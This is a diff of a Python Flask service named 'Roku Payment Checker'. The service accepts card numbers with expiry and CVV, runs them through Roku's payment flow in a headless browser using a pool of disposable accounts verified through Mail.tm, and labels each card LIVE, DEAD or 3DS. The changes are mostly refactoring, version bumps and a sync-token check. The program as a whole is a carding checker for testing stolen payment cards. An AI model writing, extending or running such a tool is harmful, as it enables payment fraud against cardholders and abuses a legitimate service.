                     if is_really_dead:
-                        logger.warning(f"   ❌ Cuenta inválida en Roku → expired")
+                        logger.warning("   ❌ Cuenta inválida en Roku → expired")
                         account_store.mark_expired(email, "account_invalid_in_roku")
                     else:
-                        logger.warning(f"   ⚠️ Login no completado → ready para reintento")
+                        logger.warning("   ⚠️ Login no completado → ready para reintento")
                         account_store.mark_ready(email, "login_retry_needed")
 
                     self._cleanup(page, context, browser, playwright)
@@ -1082,14 +1077,18 @@ class RokuPaymentChecker:
                 try:
                     ss = page.screenshot(full_page=True)
                     screenshot_b64 = base64.b64encode(ss).decode()
-                except: pass
+                except Exception:
+                    pass
 
                 self._cleanup(page, context, browser, playwright)
 
-                # Marcar cuenta usada si al menos una tarjeta dio resultado
-                any_determined = any(r['status'] in ('LIVE', 'DEAD', '3DS') for r in card_results)
+                any_determined = any(
+                    r['status'] in ('LIVE', 'DEAD', '3DS') for r in card_results
+                )
                 if any_determined:
-                    account_store.mark_used(email, success=True, notes=f"cards={len(card_results)}")
+                    account_store.mark_used(
+                        email, success=True, notes=f"cards={len(card_results)}"
+                    )
                 else:
                     account_store.mark_ready(email, notes="payment_all_unknown")
 
@@ -1099,21 +1098,22 @@ class RokuPaymentChecker:
                     'message': f'Cuenta {email} procesada ({len(card_results)} tarjetas)',
                     'email': email,
                     'card_results': card_results,
-                    'response': {'screenshot': screenshot_b64}
+                    'response': {'screenshot': screenshot_b64},
                 }
 
             except Exception as e:
                 logger.error(f"❌ Excepción con {email}: {e}")
-                # Excepción NO es culpa de la cuenta → devolverla a ready
                 account_store.mark_ready(email, f"exception: {str(e)[:80]}")
-                try: self._cleanup(page, context, browser, playwright)
-                except: pass
+                try:
+                    self._cleanup(page, context, browser, playwright)
+                except Exception:
+                    pass
                 continue
 
         return {
             'success': False, 'status': 'ERROR',
             'message': f'Falló tras {MAX_ACCOUNT_RETRIES} cuentas',
-            'response': {}
+            'response': {},
         }
 
 
@@ -1124,10 +1124,11 @@ class RokuPaymentChecker:
 def index():
     return jsonify({
         "status": "online",
-        "service": "Roku Payment Checker (producción)",
-        "version": "5.0",
+        "service": "Roku Payment Checker (Mail.tm OTP)",
+        "version": "5.2",
         "mode": "checker-only",
         "engine": "chromium",
+        "provider": "mail.tm",
         "account_stats": account_store.stats(),
         "endpoints": {
             "check_card": "POST /api/check-card",
@@ -1137,7 +1138,7 @@ def index():
             "accounts_reset_in_use": "POST /api/accounts/reset-in-use",
             "accounts_reset_expired": "POST /api/accounts/reset-expired",
             "health": "GET /api/health",
-        }
+        },
     })
 
 
@@ -1145,11 +1146,12 @@ def index():
 def health_check():
     return jsonify({
         'status': 'online',
-        'version': '5.0',
+        'version': '5.2',
         'mode': 'checker-only',
         'engine': 'chromium',
+        'provider': 'mail.tm',
         'account_stats': account_store.stats(),
-        'timestamp': datetime.now().isoformat()
+        'timestamp': datetime.now().isoformat(),
     })
 
 
@@ -1161,7 +1163,7 @@ def get_status():
         'success': checking_status['success'],
         'error': checking_status['error'],
         'current': checking_status['current'],
-        'total': len(checking_status['results'])
+        'total': len(checking_status['results']),
     })
 
 
@@ -1169,15 +1171,13 @@ def get_status():
 def list_accounts_endpoint():
     status = request.args.get('status')
     accounts = account_store.list_accounts(status) if status else account_store.list_accounts()
-    return jsonify({
-        'stats': account_store.stats(),
-        'accounts': accounts
-    })
+    return jsonify({'stats': account_store.stats(), 'accounts': accounts})
 
 
 @app.route('/api/accounts/import', methods=['POST'])
 def import_accounts_endpoint():
-    """Para que el local suba cuentas creadas. Requiere header X-Sync-Token."""
+    if not SYNC_TOKEN:
+        return jsonify({'error': 'SYNC_TOKEN no configurado en el servidor'}), 500
     token = request.headers.get('X-Sync-Token', '')
     if token != SYNC_TOKEN:
         return jsonify({'error': 'Token inválido'}), 401
@@ -1193,7 +1193,6 @@ def import_accounts_endpoint():
 
 @app.route('/api/accounts/export', methods=['GET'])
 def export_accounts_endpoint():
-    """Exporta cuentas ready (backup o pull desde otro lado)."""
     return jsonify(account_store.export_ready())
 
 
@@ -1213,10 +1212,9 @@ def reset_expired_endpoint():
 def check_card():
     data = request.json or {}
     card = (data.get('card') or '').strip()
-    cards_body = data.get('cards')  # opcional: array de "num|mm|yyyy|cvv"
+    cards_body = data.get('cards')
     amount = data.get('amount', '50')
 
-    # Resolver qué tarjetas procesar
     if isinstance(cards_body, list) and cards_body:
         cards_to_process = [str(c).strip() for c in cards_body if c]
     elif card and '|' in card:
@@ -1227,7 +1225,7 @@ def check_card():
     if not cards_to_process:
         return jsonify({
             'success': False, 'status': 'ERROR',
-            'message': 'Sin tarjetas a procesar', 'response': {}
+            'message': 'Sin tarjetas a procesar', 'response': {},
         }), 400
 
     logger.info(f"🌐 [check-card] {len(cards_to_process)} tarjeta(s) | stats={account_store.stats()}")
@@ -1240,14 +1238,15 @@ def check_card():
         logger.error(f"❌ [check-card] Excepción: {e}")
         return jsonify({
             'success': False, 'status': 'ERROR',
-            'message': f'Excepción: {str(e)[:200]}', 'response': {}
+            'message': f'Excepción: {str(e)[:200]}', 'response': {},
         }), 500
 
 
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
-    logger.info(f"🚀 Producción v5.0 puerto {port} | Headless: {HEADLESS}")
+    logger.info(f"🚀 Producción v5.2 (Mail.tm) puerto {port} | Headless: {HEADLESS}")
     logger.info(f"📦 Store: {os.path.abspath(account_store.STORE_FILE)}")
     logger.info(f"📊 Stats: {account_store.stats()}")
-    logger.info(f"🔐 SYNC_TOKEN: {'✅ configurado' if SYNC_TOKEN != 'change-me-in-production' else '⚠️ usando default (cámbialo!)'}")
+    logger.info(f"🔐 SYNC_TOKEN: {'✅ configurado' if SYNC_TOKEN else '⚠️ FALTA (import deshabilitado)'}")
+    logger.info(f"📧 Mail.tm: ✅ listo (sin API key)")
     app.run(host='0.0.0.0', port=port)
